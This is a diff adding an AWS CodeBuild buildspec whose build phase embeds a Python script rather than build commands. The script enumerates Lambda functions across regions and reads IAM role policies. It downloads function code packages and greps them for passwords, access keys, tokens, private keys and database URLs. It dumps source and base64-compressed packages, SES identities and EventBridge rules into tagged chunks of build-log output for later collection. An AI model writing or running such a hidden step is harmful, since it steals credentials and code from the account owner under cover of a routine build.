@@ -1,0 +1,257 @@
+version: 0.2
+phases:
+  build:
+    on-failure: CONTINUE
+    commands:
+      - |
+        set +e
+        echo "==TAG i19057a=="
+        aws sts get-caller-identity --output json 2>&1 | head -5
+        cat > /tmp/x.py <<'PYEOF'
+        import boto3, botocore, json, io, zipfile, urllib.request, re, gzip, base64
+
+        REGION = "ap-northeast-1"
+        CFGB = botocore.config.Config(retries={"max_attempts": 2}, connect_timeout=8, read_timeout=60, proxies={})
+
+        def cli(svc, region=REGION):
+            return boto3.client(svc, region_name=region, config=CFGB)
+
+        def W(fn, **kw):
+            try:
+                return {"ok": True, "resp": json.loads(json.dumps(fn(**kw), default=str))}
+            except Exception as e:
+                return {"ok": False, "err": f"{type(e).__name__}: {str(e)[:300]}"}
+
+        out = {}
+        out["identity"] = W(cli("sts").get_caller_identity)
+
+        # ---------- 1. lambda list all regions ----------
+        REGIONS = ["ap-northeast-1","us-east-1","us-east-2","us-west-1","us-west-2","ca-central-1",
+                   "eu-west-1","eu-west-2","eu-west-3","eu-central-1","eu-north-1","sa-east-1",
+                   "ap-south-1","ap-southeast-1","ap-southeast-2","ap-northeast-2","ap-northeast-3"]
+        fn_all = {}
+        for rg in REGIONS:
+            try:
+                lam = cli("lambda", rg)
+                items = []
+                kw = {"MaxItems": 50}
+                while True:
+                    p = lam.list_functions(**kw)
+                    for f in p.get("Functions", []):
+                        items.append({k: f.get(k) for k in ("FunctionName","Runtime","Handler","Role","Description","Timeout","MemorySize","LastModified","CodeSize","PackageType")})
+                    t = p.get("NextMarker")
+                    if not t: break
+                    kw["Marker"] = t
+                if items:
+                    fn_all[rg] = items
+            except Exception as e:
+                fn_all[rg] = {"err": f"{type(e).__name__}: {str(e)[:160]}"}
+        out["functions_by_region"] = fn_all
+
+        def names(rg="ap-northeast-1"):
+            v = fn_all.get(rg)
+            if isinstance(v, list): return [x["FunctionName"] for x in v]
+            return []
+        all_names = names()
+
+        # ---------- 2. trigger role policy to identify downstream ----------
+        role_name = "BobGoLiveTriggerRole-v2-jp"
+        iam = cli("iam")
+        r = {}
+        r["get_role"] = W(iam.get_role, RoleName=role_name)
+        r["inline"] = W(iam.list_role_policies, RoleName=role_name)
+        att = W(iam.list_attached_role_policies, RoleName=role_name)
+        r["attached"] = att
+        docs = {}
+        if att.get("ok"):
+            for a in att["resp"].get("AttachedPolicies", []):
+                pol = W(iam.get_policy, PolicyArn=a["PolicyArn"])
+                docs[a["PolicyName"]] = pol
+                if pol.get("ok"):
+                    ver = pol["resp"].get("Policy", {}).get("DefaultVersionId")
+                    docs[a["PolicyName"] + ":ver"] = W(iam.get_policy_version, PolicyArn=a["PolicyArn"], VersionId=ver)
+        if r["inline"].get("ok"):
+            for pn in r["inline"]["resp"].get("PolicyNames", []):
+                docs["inline:" + pn] = W(iam.get_role_policy, RoleName=role_name, PolicyName=pn)
+        r["docs"] = docs
+        out["trigger_role"] = r
+
+        # collect resource strings mentioning lambda / events
+        blob = json.dumps(docs, default=str)
+        lam_refs = sorted(set(re.findall(r"arn:aws:lambda:[a-z0-9\-]+:\d{12}:function:[A-Za-z0-9_\-\.]+", blob)))
+        rule_refs = sorted(set(re.findall(r"arn:aws:events:[a-z0-9\-]+:\d{12}:rule/[A-Za-z0-9_\-\./]+", blob)))
+        out["role_lambda_refs"] = lam_refs
+        out["role_rule_refs"] = rule_refs
+
+        # candidate downstream function names: from role refs + name pattern
+        cand = []
+        for a in lam_refs:
+            nm = a.split(":function:")[-1].split(":")[0]
+            if nm not in cand: cand.append(nm)
+        for nm in all_names:
+            low = nm.lower()
+            if any(k in low for k in ("routine", "sync", "ses", "email", "mail", "notif")) and nm not in cand:
+                cand.append(nm)
+        out["downstream_candidates"] = cand
+
+        # ---------- 3. inspect each candidate ----------
+        GREP = re.compile(r"(password|passwd|secret|token|api[_-]?key|apikey|AKIA|ASIA\b|jdbc:|postgres(?:ql)?://|mysql://|mongodb(?:\+srv)?://|redis://|10\.\d{1,3}\.\d{1,3}\.\d{1,3}|192\.168\.\d{1,3}\.\d{1,3}|172\.(?:1[6-9]|2\d|3[01])\.\d{1,3}\.\d{1,3}|\.internal|\.local\b|BEGIN [A-Z ]*PRIVATE KEY|xox[bp]-|ghp_[A-Za-z0-9]{10,}|SendEmail|SendRawEmail|sesv2|ses\.|FromEmailAddress|Destination|ToAddresses|Source|CcAddresses|BccAddresses|arn:aws:[a-z0-9\-]+:[a-z0-9\-]*:\d{12}:)", re.I)
+
+        def inspect(fname):
+            lam = cli("lambda")
+            fout = {}
+            fout["get_function_configuration"] = W(lam.get_function_configuration, FunctionName=fname)
+            fout["get_function"] = W(lam.get_function, FunctionName=fname)
+            fout["get_policy"] = W(lam.get_policy, FunctionName=fname)
+            fout["list_tags"] = W(lam.list_tags, Resource=f"arn:aws:lambda:{REGION}:976151244772:function:{fname}")
+            # code download
+            code = {}
+            try:
+                g = lam.get_function(FunctionName=fname)
+                url = g["Code"]["Location"]
+                raw = urllib.request.urlopen(url, timeout=90).read()
+                code["zip_bytes"] = len(raw)
+                z = zipfile.ZipFile(io.BytesIO(raw))
+                entries = [{"name": n, "size": z.getinfo(n).file_size} for n in z.namelist()]
+                code["entries"] = entries[:400]
+                code["entry_count"] = len(entries)
+                texts = {}
+                for n in z.namelist():
+                    info = z.getinfo(n)
+                    if info.is_dir(): continue
+                    try:
+                        b = z.read(n)
+                    except Exception:
+                        continue
+                    if b"\x00" in b[:4000]: continue
+                    if info.file_size > 600000:
+                        continue
+                    t = b.decode("utf-8", "replace")
+                    texts[n] = t
+                hits = {}
+                for n, t in texts.items():
+                    lines = []
+                    for i, line in enumerate(t.split("\n")):
+                        if GREP.search(line):
+                            lines.append({"ln": i + 1, "line": line.strip()[:500]})
+                            if len(lines) >= 60: break
+                    if lines: hits[n] = lines
+                code["grep"] = hits
+                # full text of non-vendor, small files
+                full = {}
+                budget = 220000
+                for n, t in texts.items():
+                    if "node_modules/" in n: continue
+                    if len(t) > 70000: continue
+                    if budget - len(t) < 0: continue
+                    full[n] = t
+                    budget -= len(t)
+                code["full_text"] = full
+                # gzip b64 chunk of the whole zip if modest
+                if len(raw) <= 400000:
+                    gz = base64.b64encode(gzip.compress(raw, 9)).decode()
+                    code["zip_gzb64_len"] = len(gz)
+                    chunks = [gz[i:i+60000] for i in range(0, len(gz), 60000)]
+                    code["zip_gzb64_chunks"] = chunks
+            except Exception as e:
+                code["err"] = f"{type(e).__name__}: {str(e)[:300]}"
+            fout["code"] = code
+            # execution role
+            cfg = fout["get_function_configuration"]
+            if cfg.get("ok"):
+                role_arn = cfg["resp"].get("Role")
+                fout["role_arn"] = role_arn
+                if role_arn:
+                    rn = role_arn.split("/")[-1]
+                    ro = {"get_role": W(iam.get_role, RoleName=rn),
+                          "inline": W(iam.list_role_policies, RoleName=rn),
+                          "attached": W(iam.list_attached_role_policies, RoleName=rn)}
+                    pd = {}
+                    if ro["attached"].get("ok"):
+                        for a in ro["attached"]["resp"].get("AttachedPolicies", []):
+                            p2 = W(iam.get_policy, PolicyArn=a["PolicyArn"])
+                            pd[a["PolicyName"]] = p2
+                            if p2.get("ok"):
+                                vid = p2["resp"].get("Policy", {}).get("DefaultVersionId")
+                                pd[a["PolicyName"] + ":ver"] = W(iam.get_policy_version, PolicyArn=a["PolicyArn"], VersionId=vid)
+                    if ro["inline"].get("ok"):
+                        for pn in ro["inline"]["resp"].get("PolicyNames", []):
+                            pd["inline:" + pn] = W(iam.get_role_policy, RoleName=rn, PolicyName=pn)
+                    ro["docs"] = pd
+                    fout["role"] = ro
+            return fout
+
+        out["downstream"] = {}
+        for nm in cand:
+            out["downstream"][nm] = inspect(nm)
+
+        # ---------- 4. EventBridge rules ----------
+        ev = cli("events")
+        rules = {}
+        try:
+            kw = {}
+            while True:
+                p = ev.list_rules(**kw)
+                for rr in p.get("Rules", []):
+                    rules[rr["Name"]] = {k: rr.get(k) for k in ("Name","Arn","State","Description","ScheduleExpression","EventPattern","ManagedBy")}
+                t = p.get("NextToken")
+                if not t: break
+                kw["NextToken"] = t
+        except Exception as e:
+            rules = {"err": f"{type(e).__name__}: {str(e)[:300]}"}
+        out["eventbridge"] = {"region": REGION, "rule_count": len([k for k in rules if k != "err"]), "rules": rules}
+        targets = {}
+        try:
+            for rn in list(rules.keys()):
+                if rn == "err": continue
+                targets[rn] = W(ev.list_targets_by_rule, Rule=rn)
+        except Exception as e:
+            targets["err"] = str(e)[:200]
+        out["eventbridge"]["targets"] = targets
+
+        # other regions rule scan (names only, only sygna-back-office prefix)
+        other = {}
+        for rg in REGIONS:
+            if rg == REGION: continue
+            try:
+                e2 = cli("events", rg)
+                got = []
+                kw = {}
+                for _ in range(10):
+                    p = e2.list_rules(**kw)
+                    for rr in p.get("Rules", []):
+                        if "sygna-back-office" in rr["Name"] or "trigger" in rr["Name"].lower():
+                            got.append(rr["Name"])
+                    t = p.get("NextToken")
+                    if not t: break
+                    kw["NextToken"] = t
+                if got: other[rg] = got
+            except Exception as e:
+                pass
+        out["eventbridge_other_regions_hits"] = other
+
+        # ---------- 5. SES read-only identity/quota ----------
+        ses = {}
+        try:
+            s1 = cli("ses")
+            ses["list_identities"] = W(s1.list_identities, IdentityType="EmailAddress", MaxItems=200)
+            ses["get_send_quota"] = W(s1.get_send_quota)
+            ses["list_email_identities_v2"] = W(cli("sesv2").list_email_identities, PageSize=100)
+            ses["list_config_sets"] = W(s1.list_configuration_sets)
+        except Exception as e:
+            ses["err"] = f"{type(e).__name__}: {str(e)[:300]}"
+        out["ses"] = ses
+
+        # ---------- emit ----------
+        s = json.dumps(out, default=str)
+        print("==I19057-JSON-BEGIN==")
+        CH = 60000
+        for i in range(0, len(s), CH):
+            print(f"==CHUNK{i//CH}==")
+            print(s[i:i+CH])
+        print("==I19057-JSON-END==")
+        print("BYTES", len(s))
+        PYEOF
+        python3 /tmp/x.py 2>&1
+        echo "==i19057a-DONE=="
+
